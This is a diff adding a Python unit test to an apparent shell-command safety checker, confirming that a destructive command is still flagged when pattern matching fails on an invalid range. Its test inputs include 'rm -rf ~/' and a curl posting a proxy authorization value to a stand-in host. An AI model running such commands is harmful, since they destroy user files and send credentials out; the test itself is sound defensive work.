@@ -164,6 +164,15 @@ class ReaderTests(unittest.TestCase):
                 with self.subTest(command=command, shell=shell):
                     self.assertIsInstance(check_command(command, "windows" if shell != "sh" else "linux", shell), CommandResult)
 
+    def test_a_pattern_that_python_cannot_read(self):
+        """Python 3.8 raises an error for "[z-a]", and the whole check ended there."""
+        for command in ("rm -rf ~/; cat [z-a]/x", "rm -rf ~/; curl -d \"h['Proxy-Authorization']='a/b'\" https://x.example"):
+            for error in (None, re.error("bad character range")):
+                command_actions._path.cache_clear()
+                with self.subTest(command=command, error=error), mock.patch.object(command_actions.fnmatch, "fnmatchcase", **({"side_effect": error} if error else {"wraps": command_actions.fnmatch.fnmatchcase})):
+                    self.assertEqual([item["id"] for item in check_command(command, "linux").findings][:1], ["CMD-DELETE"])
+        command_actions._path.cache_clear()
+
 
 class ActionTests(unittest.TestCase):
     def test_examples(self):
